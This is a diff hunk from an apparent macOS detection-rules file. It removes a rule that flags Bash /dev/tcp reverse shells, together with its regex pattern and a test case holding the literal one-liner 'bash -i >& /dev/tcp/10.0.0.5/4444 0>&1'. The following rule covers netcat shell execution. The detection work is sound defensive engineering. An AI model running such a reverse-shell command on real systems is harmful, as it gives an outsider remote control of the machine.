@@ -5048,41 +5048,6 @@
    }
   },
   {
-   "id": "macos-reverse-shell-dev-tcp",
-   "name": "Bash /dev/tcp reverse shell",
-   "description": "A shell redirects its stdio to /dev/tcp.",
-   "tactic": "Execution",
-   "technique": "T1059.004",
-   "technique_name": "Command and Scripting Interpreter: Unix Shell",
-   "severity": "critical",
-   "os": "any",
-   "event_type": "process",
-   "match": {
-    "field": "command",
-    "op": "regex",
-    "pattern": "(bash|sh|zsh)\\s+-i\\b.*[<>&]+\\s*/dev/tcp/|exec\\s+\\d+<>/dev/tcp/"
-   },
-   "tags": [
-    "macos",
-    "reverse-shell"
-   ],
-   "batch": "a2-macos",
-   "tests": {
-    "positive": [
-     {
-      "executable": "/bin/bash",
-      "command": "bash -i >& /dev/tcp/10.0.0.5/4444 0>&1"
-     }
-    ],
-    "negative": [
-     {
-      "executable": "/bin/bash",
-      "command": "bash -i"
-     }
-    ]
-   }
-  },
-  {
    "id": "macos-reverse-shell-netcat-exec",
    "name": "Netcat with shell execution",
    "description": "nc or ncat started with -e or -c to attach a shell.",
